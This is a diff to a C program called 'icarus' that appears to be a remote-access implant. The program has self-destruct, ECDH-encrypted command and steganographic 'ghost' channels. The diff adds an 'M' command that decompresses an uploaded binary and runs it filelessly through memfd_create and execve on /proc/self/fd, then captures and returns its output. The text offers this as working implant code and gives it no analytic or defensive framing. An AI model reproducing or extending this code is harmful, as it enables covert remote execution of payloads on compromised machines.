@@ -42,6 +42,7 @@
   #ifdef __linux__
     #include <sys/prctl.h>
     #include <sys/ptrace.h>
+    #include <sys/syscall.h>
   #endif
   typedef int icarus_sock_t;
   #define ICARUS_BAD_SOCK  (-1)
@@ -119,6 +120,7 @@ typedef struct {
 #define VERB_CMD_KILL     'K'
 #define VERB_CMD_HELLO    'H'
 #define VERB_CMD_ACTIVATE 'A'
+#define VERB_CMD_MEMEXEC  'M'
 
 #define VERB_RPL_ACK    0x80
 #define VERB_RPL_DATA   0x81
@@ -874,7 +876,53 @@ static void self_destruct_cleanup(void) {
 #endif
 
 /* ================================================================
- *  FAST MODE — Phase 2 encrypted protocol
+ *  IN-MEMORY EXEC — memfd_create + execve(/proc/self/fd)
+ * ================================================================ */
+
+#ifdef __linux__
+static int memfd_exec(const unsigned char *bin, int bin_len, int debug) {
+    int mfd = (int)syscall(SYS_memfd_create, "", 1U);
+    if (mfd < 0) return -1;
+    if (write(mfd, bin, (size_t)bin_len) != bin_len)
+        { close(mfd); return -1; }
+
+    int pfd[2];
+    if (pipe(pfd) < 0) { close(mfd); return -1; }
+
+    pid_t pid = fork();
+    if (pid == 0) {
+        close(pfd[0]);
+        dup2(pfd[1], STDOUT_FILENO);
+        dup2(pfd[1], STDERR_FILENO);
+        close(pfd[1]);
+        char fdpath[32];
+        snprintf(fdpath, sizeof(fdpath), "/proc/self/fd/%d", mfd);
+        char *argv[] = {"a", NULL};
+        char *envp[] = {NULL};
+        execve(fdpath, argv, envp);
+        _exit(127);
+    }
+    close(pfd[1]);
+    close(mfd);
+
+    if (pid < 0) { close(pfd[0]); return -1; }
+
+    g_outlen = 0; g_outpos = 0;
+    ssize_t r;
+    while ((r = read(pfd[0], g_outbuf + g_outlen,
+                     (size_t)(OUTBUF_MAX - g_outlen))) > 0)
+        g_outlen += (int)r;
+    close(pfd[0]);
+    waitpid(pid, NULL, 0);
+
+    if (debug) fprintf(stderr, "[icarus] memfd exec: %dB binary, %dB output\n",
+                       bin_len, g_outlen);
+    return 0;
+}
+#endif
+
+/* ================================================================
+ *  FAST MODE — encrypted protocol
  * ================================================================ */
 
 static int build_reply(unsigned char *frame, uint8_t verb,
@@ -993,6 +1041,27 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         g_session_pending = 0;
         if (debug) fprintf(stderr, "[icarus] ECDH session active\n");
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_MEMEXEC:
+#ifdef __linux__
+        if (!g_upload_mode)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        {
+            unsigned char *bin = g_outbuf;
+            int bin_len = g_outlen;
+            unsigned char *dec = malloc(OUTBUF_MAX);
+            if (dec) {
+                uLongf dl = OUTBUF_MAX;
+                if (uncompress(dec, &dl, g_outbuf, (uLong)g_outlen) == Z_OK)
+                    { bin = dec; bin_len = (int)dl; }
+            }
+            int ok = (memfd_exec(bin, bin_len, debug) == 0);
+            if (dec) free(dec);
+            g_upload_mode = 0; g_upload_size = 0; g_filepath[0] = '\0';
+            return build_reply(reply, ok ? VERB_RPL_ACK : VERB_RPL_ERR, NULL, 0);
+        }
+#else
+        return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+#endif
     default:
         return 0;
     }
@@ -1142,6 +1211,25 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
             break;
         case 'K':
             g_self_destruct = 1;
+            break;
+        case 'M':
+#ifdef __linux__
+            if (!g_upload_mode) break;
+            {
+                unsigned char *bin = g_outbuf;
+                int bin_len = g_outlen;
+                unsigned char *dec = malloc(OUTBUF_MAX);
+                if (dec) {
+                    uLongf dl = OUTBUF_MAX;
+                    if (uncompress(dec, &dl, g_outbuf, (uLong)g_outlen) == Z_OK)
+                        { bin = dec; bin_len = (int)dl; }
+                }
+                memfd_exec(bin, bin_len, debug);
+                if (dec) free(dec);
+                g_upload_mode = 0; g_upload_size = 0; g_filepath[0] = '\0';
+                g_stego_sending = 1; g_stego_seq = 0;
+            }
+#endif
             break;
         }
         break;
